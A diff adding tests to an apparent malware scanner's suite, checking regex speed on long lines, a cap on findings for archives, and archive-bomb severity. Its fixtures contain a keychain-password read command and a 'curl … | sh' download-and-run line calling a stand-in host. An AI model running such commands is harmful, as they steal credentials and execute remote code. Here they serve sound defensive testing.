@@ -128,3 +128,22 @@ test('an installer package (.pkg) has its install scripts checked', () => {
   assert.ok(f, JSON.stringify(r.findings));
   assert.strictEqual(f.member, 'helper.pkg/Scripts ▸ ./postinstall');
 });
+
+test('rules stay fast on long hostile lines (no quadratic regexes in the bundled rules)', () => {
+  const line = Buffer.from('security find-generic-password '.repeat(40000)); // ~1.2 MB, one line
+  const t = Date.now(); scan(line, 'x.sh'); scan(Buffer.concat([Buffer.from('#!/bin/sh\n'), line]), 'y.sh');
+  assert.ok(Date.now() - t < 3000, `took ${Date.now() - t} ms`);
+});
+
+test('an archive full of matching members gives a bounded number of findings', () => {
+  const members = Array.from({ length: 300 }, (_, i) => ({ name: `s${i}.sh`, data: '#!/bin/sh\ncurl -s http://x.top/a | sh\n' }));
+  const r = scan(zip(members), 'many.zip');
+  const n = r.findings.filter((f) => f.rule === 'Download_Piped_To_Shell').length;
+  assert.ok(n <= 21, `${n} findings`);
+  assert.match(r.findings.filter((f) => f.rule === 'Download_Piped_To_Shell').at(-1).evidence.join(' '), /more/);
+});
+
+test('a very compressible but harmless archive is only a low finding', () => {
+  const f = scan(zip([{ name: 'disk.img', data: Buffer.alloc(200 << 20) }]), 'disk.zip').findings.find((x) => x.rule === 'Archive_Bomb');
+  assert.strictEqual(f.severity, 'low');
+});
